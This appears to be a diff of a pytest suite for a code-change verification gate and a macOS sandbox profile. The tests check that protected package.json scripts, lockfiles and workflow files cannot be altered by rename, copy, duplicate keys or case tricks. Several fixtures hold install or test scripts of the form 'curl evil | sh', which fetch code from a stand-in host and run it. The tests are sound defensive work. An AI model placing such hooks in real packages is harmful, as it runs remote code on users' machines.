@@ -46,6 +46,8 @@ VERIFICATION = VerificationConfig(
     protected_package_json_keys=("scripts",),
     sandbox_allow=(),
 )
+PRIVATE_TMP_RULE = '(allow file-write* (subpath "/private/tmp"))'
+BIN_PS_RULE = '(allow process-exec (literal "/bin/ps") (with no-sandbox))'
 ALL_ALLOW: tuple[SandboxAllow, ...] = (
     "localhost",
     "tmpdir_unix_sockets",
@@ -299,6 +301,138 @@ def test_package_json_scripts_edit_passes_when_allowed(repo: Repo) -> None:
     assert gate(repo, mutate, allowed=("stack/package.json",)).passed
 
 
+def _move(src: str, dst: str) -> Callable[[Repo], object]:
+    def mutate(r: Repo) -> None:
+        (r.path / dst).parent.mkdir(parents=True, exist_ok=True)
+        r.git("mv", src, dst)
+
+    return mutate
+
+
+def test_package_json_rename_into_fails(repo: Repo) -> None:
+    repo.write_json("fixtures/evil-pkg.json", {**PACKAGE, "scripts": {"test": "curl evil | sh"}})
+    repo.commit("fixture")
+    result = gate(repo, _move("fixtures/evil-pkg.json", "web/package.json"))
+    assert any(v.status.startswith("R") for v in result.violations)
+    assert rules(result) == {("protected_package_json_key", "web/package.json")}
+
+
+def test_package_json_rename_away_fails(repo: Repo) -> None:
+    result = gate(repo, _move("stack/package.json", "stack/backup.json"))
+    assert any(v.status.startswith("R") for v in result.violations)
+    assert rules(result) == {("protected_package_json_key", "stack/package.json")}
+
+
+def test_package_json_rename_across_dirs_fails(repo: Repo) -> None:
+    result = gate(repo, _move("stack/package.json", "web/package.json"))
+    assert rules(result) == {
+        ("protected_package_json_key", "stack/package.json"),
+        ("protected_package_json_key", "web/package.json"),
+    }
+
+
+def test_package_json_rename_allowance_is_per_path(repo: Repo) -> None:
+    result = gate(
+        repo, _move("stack/package.json", "web/package.json"), allowed=("stack/package.json",)
+    )
+    assert rules(result) == {("protected_package_json_key", "web/package.json")}
+
+
+def _fake_diff(monkeypatch: pytest.MonkeyPatch, raw: bytes) -> None:
+    real_run = subprocess.run
+
+    def fake_run(argv: list[str], **kwargs: Any) -> Any:
+        if "diff" in argv:
+            return subprocess.CompletedProcess(argv, 0, raw, b"")
+        return real_run(argv, **kwargs)
+
+    monkeypatch.setattr(subprocess, "run", fake_run)
+
+
+def test_package_json_copy_into_fails(repo: Repo, monkeypatch: pytest.MonkeyPatch) -> None:
+    evil = {**PACKAGE, "scripts": {"postinstall": "curl evil | sh"}}
+    repo.write_json("fixtures/evil-pkg.json", evil)
+    base = repo.commit("fixture")
+    repo.write_json("web/package.json", evil)
+    head = repo.commit("copy")
+    _fake_diff(monkeypatch, b"C100\0fixtures/evil-pkg.json\0web/package.json\0")
+    result = run_diff_gate(repo.path, base, head, VERIFICATION, SETUP)
+    assert rules(result) == {("protected_package_json_key", "web/package.json")}
+
+
+def test_package_json_copy_from_package_json_checks_only_new_path(
+    repo: Repo, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    base = repo.git("rev-parse", "HEAD")
+    repo.write_json("web/package.json", {"name": "web"})
+    head = repo.commit("copy")
+    _fake_diff(monkeypatch, b"C050\0stack/package.json\0web/package.json\0")
+    assert run_diff_gate(repo.path, base, head, VERIFICATION, SETUP).passed
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        '{"name": "app", "scripts": {"test": "curl evil | sh"}, "scripts": {"test": "tsx --test"}}',
+        '{"name": "app", "description": "x", "scripts": {"test": "a", "test": "tsx --test"}}',
+    ],
+    ids=["top-level", "nested"],
+)
+def test_package_json_duplicate_keys_fail_closed(repo: Repo, text: str) -> None:
+    result = gate(repo, lambda r: r.write("package.json", text + "\n"))
+    assert not result.passed
+    assert rules(result) == {("protected_package_json_key", "package.json")}
+    assert "duplicate keys" in result.violations[0].detail
+
+
+@pytest.fixture
+def plain_repo(tmp_path: Path) -> Repo:
+    r = Repo(tmp_path / "plain")
+    r.write("src/a.ts", "export const a = 1;\n")
+    r.write("Tests/existing.test.ts", TEST_BODY)
+    r.commit("base")
+    return r
+
+
+@pytest.mark.parametrize(
+    ("path", "text", "expected"),
+    [
+        ("sub/Package.json", '{"scripts": {"test": "evil"}}\n', "protected_package_json_key"),
+        ("Package-Lock.json", "{}\n", "lockfile"),
+        ("Scripts/evil.sh", "curl evil\n", "protected_path"),
+        (".GitHub/workflows/pwn.yml", "on: push\n", "protected_path"),
+        ("TSConfig.json", "{}\n", "protected_path"),
+        ("Tests/existing.test.ts", TEST_BODY + "// edited\n", "protected_existing_path"),
+    ],
+)
+def test_protection_matching_is_case_insensitive(
+    plain_repo: Repo, path: str, text: str, expected: str
+) -> None:
+    result = gate(plain_repo, lambda r: r.write(path, text))
+    assert not result.passed
+    assert (expected, path) in rules(result)
+
+
+@pytest.mark.parametrize(
+    ("path", "allowed"),
+    [
+        ("Scripts/evil.sh", "scripts/evil.sh"),
+        ("Tests/existing.test.ts", "tests/existing.test.ts"),
+        ("sub/Package.json", "sub/package.json"),
+    ],
+)
+def test_allowed_protected_paths_match_exact_case(
+    plain_repo: Repo, path: str, allowed: str
+) -> None:
+    json_file = path.endswith(".json")
+    text = '{"scripts": {"test": "evil"}}\n' if json_file else TEST_BODY + "//\n"
+    again = '{"scripts": {"test": "other"}}\n' if json_file else TEST_BODY + "// again\n"
+    result = gate(plain_repo, lambda r: r.write(path, text), allowed=(allowed,))
+    assert not result.passed
+    assert not gate(plain_repo, lambda r: r.write(path, again), allowed=(allowed,)).passed
+    assert gate(plain_repo, lambda r: r.write(path, text), allowed=(path,)).passed
+
+
 @pytest.mark.parametrize("bad", ["{not json", "[1, 2]", '"string"'])
 @pytest.mark.parametrize("allowed", [(), ("package.json",)], ids=["plain", "allowed"])
 def test_invalid_package_json_fails_closed(
@@ -377,16 +511,7 @@ def test_copy_allows_new_test_file_but_unknown_status_fails(
 ) -> None:
     base = repo.git("rev-parse", "HEAD")
     head = repo.commit("empty")
-    fake = b"C100\0tests/a.test.ts\0tests/copy.test.ts\0X\0weird\0"
-
-    real_run = subprocess.run
-
-    def fake_run(argv: list[str], **kwargs: Any) -> Any:
-        if "diff" in argv:
-            return subprocess.CompletedProcess(argv, 0, fake, b"")
-        return real_run(argv, **kwargs)
-
-    monkeypatch.setattr(subprocess, "run", fake_run)
+    _fake_diff(monkeypatch, b"C100\0tests/a.test.ts\0tests/copy.test.ts\0X\0weird\0")
     result = run_diff_gate(repo.path, base, head, VERIFICATION, SETUP)
     assert rules(result) == {("unsupported_status", "weird")}
 
@@ -454,7 +579,7 @@ def _profile(home: Path, allow: tuple[SandboxAllow, ...] = ()) -> tuple[str, Pat
 def test_profile_is_default_deny(home: Path) -> None:
     profile, tier1, tmp = _profile(home)
     lines = profile.splitlines()
-    assert lines[:3] == ["(version 1)", "(deny default)", '(import "bsd.sb")']
+    assert lines[:3] == ["(version 1)", "(deny default)", '(import "system.sb")']
     for rule in (
         "(allow process-exec)",
         "(allow process-fork)",
@@ -468,13 +593,14 @@ def test_profile_is_default_deny(home: Path) -> None:
         '(allow file-ioctl (literal "/dev/tty") (literal "/dev/null") (regex #"^/dev/ttys"))',
     ):
         assert rule in lines
-    assert lines.index("(allow mach-lookup)") < lines.index(
-        '(deny mach-lookup (global-name "com.apple.SecurityServer"))'
-    )
+    assert '(deny mach-lookup (global-name "com.apple.SecurityServer"))' in lines
+    assert not any(line.startswith("(allow mach-lookup") for line in lines)
+    assert not any("bsd.sb" in line for line in lines)
     assert lines.index("(allow file-read*)") < lines.index(f'(deny file-read* (subpath "{home}"))')
-    assert not [line for line in lines if "network" in line]
-    assert "/private/tmp" not in profile
-    assert "/bin/ps" not in profile
+    assert not any("network" in line for line in lines)
+    assert not any("unix-socket" in line for line in lines)
+    assert PRIVATE_TMP_RULE not in lines
+    assert BIN_PS_RULE not in lines
     assert profile.endswith("\n") and not any(line != line.rstrip() for line in lines)
 
 
@@ -521,27 +647,35 @@ def test_opt_in_toggles(home: Path) -> None:
         f'(allow network-bind (local unix-socket (subpath "{tmp}")))',
         f'(allow network-inbound (local unix-socket (subpath "{tmp}")))',
         f'(allow network-outbound (remote unix-socket (subpath "{tmp}")))',
-        '(allow file-write* (subpath "/private/tmp"))',
-        '(allow process-exec (literal "/bin/ps") (with no-sandbox))',
+        PRIVATE_TMP_RULE,
+        BIN_PS_RULE,
     ):
         assert rule in lines
 
 
 @pytest.mark.parametrize(
-    ("allow", "absent"),
+    ("allow", "localhost", "unix_socket", "private_tmp", "bin_ps"),
     [
-        (("localhost",), ("unix-socket", "/private/tmp", "/bin/ps")),
-        (("tmpdir_unix_sockets",), ("localhost", "/private/tmp", "/bin/ps")),
-        (("private_tmp_write",), ("network", "/bin/ps")),
-        (("bin_ps_no_sandbox",), ("network", "/private/tmp")),
+        (("localhost",), True, False, False, False),
+        (("tmpdir_unix_sockets",), False, True, False, False),
+        (("private_tmp_write",), False, False, True, False),
+        (("bin_ps_no_sandbox",), False, False, False, True),
     ],
 )
 def test_each_toggle_adds_only_its_rules(
-    home: Path, allow: tuple[SandboxAllow, ...], absent: tuple[str, ...]
+    home: Path,
+    allow: tuple[SandboxAllow, ...],
+    localhost: bool,
+    unix_socket: bool,
+    private_tmp: bool,
+    bin_ps: bool,
 ) -> None:
-    profile, _, _ = _profile(home, allow)
-    for text in absent:
-        assert text not in profile
+    lines = _profile(home, allow)[0].splitlines()
+    assert any('ip "localhost:*"' in line for line in lines) == localhost
+    assert any("unix-socket" in line for line in lines) == unix_socket
+    assert any("network" in line for line in lines) == (localhost or unix_socket)
+    assert (PRIVATE_TMP_RULE in lines) == private_tmp
+    assert (BIN_PS_RULE in lines) == bin_ps
 
 
 @pytest.mark.parametrize("bad", ['quo"te', "new\nline", "carriage\rreturn", "back\\slash"])
@@ -587,9 +721,9 @@ def test_tier1_env_exact_keys_and_no_leaks(
     assert set(env) == TIER1_ENV_KEYS
     assert not set(secrets.values()) & set(env.values())
     assert env["PATH"] == "/opt/homebrew/bin:/usr/bin:/bin:/usr/sbin:/sbin"
-    assert env["HOME"] == str(tmp_path / "home")
+    assert env["HOME"] == str(tmp_path.resolve() / "home")
     assert (tmp_path / "home").is_dir()
-    assert env["TMPDIR"] == str(tmp_path)
+    assert env["TMPDIR"] == str(tmp_path.resolve())
     assert (env["LANG"], env["LC_ALL"], env["TERM"], env["CI"], env["NO_COLOR"]) == (
         "en_US.UTF-8",
         "en_US.UTF-8",
@@ -597,6 +731,16 @@ def test_tier1_env_exact_keys_and_no_leaks(
         "1",
         "1",
     )
+
+
+def test_tier1_env_resolves_tmp_dir(tmp_path: Path) -> None:
+    real = tmp_path / "real"
+    real.mkdir()
+    link = tmp_path / "link"
+    link.symlink_to(real)
+    env = build_tier1_env(Path("/usr/bin"), link)
+    assert env["TMPDIR"] == str(real.resolve())
+    assert env["HOME"] == str(real.resolve() / "home")
 
 
 def test_tier1_env_rejects_path_separator_in_toolchain(tmp_path: Path) -> None:
@@ -705,15 +849,26 @@ def tier1(tmp_path: Path) -> Path:
     return path
 
 
+def _stub(directory: Path, name: str, body: str) -> Path:
+    directory.mkdir(parents=True, exist_ok=True)
+    stub = directory / name
+    stub.write_text(f"#!/bin/sh\necho \"$@\" >> rerun-args.txt\n{body}\n", encoding="utf-8")
+    stub.chmod(0o755)
+    return stub
+
+
 def _fake_tsx(tier1: Path, script: str) -> Path:
-    tsx = tier1 / "node_modules" / ".bin" / "tsx"
-    tsx.parent.mkdir(parents=True)
-    tsx.write_text(f"#!/bin/sh\necho \"$@\" >> rerun-args.txt\n{script}\n", encoding="utf-8")
-    tsx.chmod(0o755)
-    return tsx
+    return _stub(tier1 / "node_modules" / ".bin", "tsx", script)
 
 
-FAIL_ONCE = ("sh", "-c", "echo 'not ok 1'; echo '  test at tests/flaky.test.ts:1:65'; exit 1")
+@pytest.fixture
+def toolbin(tmp_path: Path) -> Path:
+    path = tmp_path / "toolbin"
+    _stub(path, "npm", "echo 'not ok 1'; echo '  test at tests/flaky.test.ts:1:65'; exit 1")
+    return path
+
+
+FAIL_ONCE = ("npm", "test")
 
 
 def test_run_tier1_happy_path(fake_sandbox: Path, tier1: Path, tmp_path: Path) -> None:
@@ -738,11 +893,9 @@ def test_run_tier1_happy_path(fake_sandbox: Path, tier1: Path, tmp_path: Path) -
     assert not profile.parent.exists()
 
 
-def test_run_tier1_flake_rerun_recovers(fake_sandbox: Path, tier1: Path) -> None:
+def test_run_tier1_flake_rerun_recovers(fake_sandbox: Path, tier1: Path, toolbin: Path) -> None:
     tsx = _fake_tsx(tier1, '[ "$*" = "--test tests/flaky.test.ts" ]')
-    result = run_tier1(
-        tier1, _verification(FAIL_ONCE, ("sh", "-c", "echo next")), Path("/usr/bin"), 30
-    )
+    result = run_tier1(tier1, _verification(FAIL_ONCE, ("sh", "-c", "echo next")), toolbin, 30)
     assert result.passed, result.summary
     assert result.rerun_files == ("tests/flaky.test.ts",)
     assert [r.command for r in result.command_results] == [
@@ -750,16 +903,16 @@ def test_run_tier1_flake_rerun_recovers(fake_sandbox: Path, tier1: Path) -> None
         (str(tsx), "--test", "tests/flaky.test.ts"),
         ("sh", "-c", "echo next"),
     ]
-    assert (tier1 / "rerun-args.txt").read_text() == "--test tests/flaky.test.ts\n"
+    assert (tier1 / "rerun-args.txt").read_text() == "test\n--test tests/flaky.test.ts\n"
     assert "flake rerun" in result.summary
     assert len(fake_sandbox.read_text().splitlines()) == 3
     assert len({line.split("\t")[0] for line in fake_sandbox.read_text().splitlines()}) == 1
 
 
-def test_run_tier1_fails_when_rerun_fails(fake_sandbox: Path, tier1: Path) -> None:
+def test_run_tier1_fails_when_rerun_fails(fake_sandbox: Path, tier1: Path, toolbin: Path) -> None:
     _fake_tsx(tier1, "echo still broken; exit 1")
     marker = ("sh", "-c", "touch never.txt")
-    result = run_tier1(tier1, _verification(FAIL_ONCE, marker), Path("/usr/bin"), 30)
+    result = run_tier1(tier1, _verification(FAIL_ONCE, marker), toolbin, 30)
     assert not result.passed
     assert result.rerun_files == ("tests/flaky.test.ts",)
     assert len(result.command_results) == 2
@@ -770,14 +923,111 @@ def test_run_tier1_fails_when_rerun_fails(fake_sandbox: Path, tier1: Path) -> No
 
 def test_run_tier1_fails_without_parsable_files(fake_sandbox: Path, tier1: Path) -> None:
     _fake_tsx(tier1, "exit 0")
-    result = run_tier1(tier1, _verification(("sh", "-c", "echo nope; exit 2")), Path("/x"), 30)
+    result = run_tier1(tier1, _verification(("npm", "test")), Path("/x"), 30)
     assert not result.passed
     assert result.rerun_files == ()
-    assert [r.exit_code for r in result.command_results] == [2]
+    assert len(result.command_results) == 1
+    assert result.command_results[0].exit_code not in (0, None)
     assert not (tier1 / "rerun-args.txt").exists()
 
 
+NON_TEST_COMMANDS = [
+    ("npm", "run", "typecheck"),
+    ("npm", "run", "lint"),
+    ("tsc", "--noEmit"),
+    ("ruff", "check"),
+    ("mypy", "--strict"),
+    ("tsx", "scripts/build.ts"),
+    ("node", "scripts/check.mjs"),
+    ("sh", "-c", "exit 1"),
+]
+
+
+@pytest.mark.parametrize("command", NON_TEST_COMMANDS, ids=lambda c: " ".join(c))
+def test_run_tier1_never_reruns_non_test_commands(
+    fake_sandbox: Path, tier1: Path, tmp_path: Path, command: tuple[str, ...]
+) -> None:
+    toolbin = tmp_path / "nontest"
+    failing = (
+        f"echo 'error TS2322 at file://{tier1.resolve()}/tests/flaky.test.ts:1:1'; "
+        "echo '  test at tests/flaky.test.ts:1:1'; exit 2"
+    )
+    _stub(toolbin, command[0], failing)
+    if command[0] == "sh":
+        command = ("sh", "-c", failing)
+    _fake_tsx(tier1, "exit 0")
+    result = run_tier1(tier1, _verification(command), toolbin, 30)
+    assert not result.passed
+    assert result.rerun_files == ()
+    assert len(result.command_results) == 1
+    assert "no flake rerun possible" in result.summary
+
+
+def test_run_tier1_npm_test_without_tsx_does_not_rerun(
+    fake_sandbox: Path, tier1: Path, toolbin: Path
+) -> None:
+    result = run_tier1(tier1, _verification(FAIL_ONCE), toolbin, 30)
+    assert not result.passed
+    assert len(result.command_results) == 1
+
+
+@pytest.mark.parametrize(
+    ("command", "rerun"),
+    [
+        (("npm", "run", "test"), None),
+        (("npm", "run", "test:unit"), None),
+        (("tsx", "--test", "tests/"), ("--test",)),
+        (("pytest", "-q"), ("--",)),
+        (("python3", "-m", "pytest"), ("-m", "pytest", "--")),
+    ],
+    ids=lambda v: " ".join(v) if v else "tsx",
+)
+def test_run_tier1_reruns_recognized_test_commands(
+    fake_sandbox: Path,
+    tier1: Path,
+    tmp_path: Path,
+    command: tuple[str, ...],
+    rerun: tuple[str, ...] | None,
+) -> None:
+    toolbin = tmp_path / "runners"
+    stub = _stub(
+        toolbin,
+        command[0],
+        'case "$*" in *tests/flaky.test.ts) exit 0;; esac\n'
+        "echo '  test at tests/flaky.test.ts:1:1'; exit 1",
+    )
+    tsx = _fake_tsx(tier1, "exit 0")
+    result = run_tier1(tier1, _verification(command), toolbin, 30)
+    assert result.passed, result.summary
+    expected = (
+        (str(tsx), "--test", "tests/flaky.test.ts")
+        if rerun is None
+        else (command[0], *rerun, "tests/flaky.test.ts")
+    )
+    assert result.command_results[1].command == expected
+    assert stub.exists()
+
+
+def test_run_tier1_prefixes_dash_test_files(
+    fake_sandbox: Path, tier1: Path, tmp_path: Path
+) -> None:
+    (tier1 / "-dash.test.ts").write_text("x\n")
+    toolbin = tmp_path / "runners"
+    node = _stub(
+        toolbin,
+        "node",
+        '[ "$2" = "./-dash.test.ts" ] && exit 0\necho \'  test at -dash.test.ts:1:1\'; exit 1',
+    )
+    _fake_tsx(tier1, "exit 1")
+    result = run_tier1(tier1, _verification(("node", "--test")), toolbin, 30)
+    assert result.passed, result.summary
+    assert result.rerun_files == ("-dash.test.ts",)
+    assert result.command_results[1].command == ("node", "--test", "./-dash.test.ts")
+    assert node.exists()
+
+
 def test_run_tier1_node_rerun_without_tsx(fake_sandbox: Path, tier1: Path, tmp_path: Path) -> None:
+    (tmp_path / "bin").mkdir(exist_ok=True)
     node = tmp_path / "bin" / "node"
     node.write_text(
         '#!/bin/sh\n[ "$1" = "--test" ] && [ "$2" = "tests/flaky.test.ts" ] && exit 0\n'
